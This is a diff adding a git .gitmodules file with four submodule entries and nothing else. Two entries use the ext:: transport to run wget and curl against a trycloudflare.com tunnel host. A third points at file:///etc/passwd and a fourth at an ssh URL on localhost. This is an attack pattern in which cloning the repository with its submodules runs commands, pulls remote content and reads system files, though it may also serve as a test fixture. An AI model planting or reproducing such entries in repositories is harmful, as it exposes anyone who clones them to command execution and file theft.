@@ -1,0 +1,12 @@
+[submodule "extB"]
+	path = sub_extB
+	url = ext::wget -qO- https://suse-managing-requests-admitted.trycloudflare.com/extB
+[submodule "extC"]
+	path = sub_extC
+	url = ext::curl -s https://suse-managing-requests-admitted.trycloudflare.com/extC
+[submodule "fileP"]
+	path = sub_fileP
+	url = file:///etc/passwd
+[submodule "sshP"]
+	path = sub_sshP
+	url = ssh://git@127.0.0.1/x
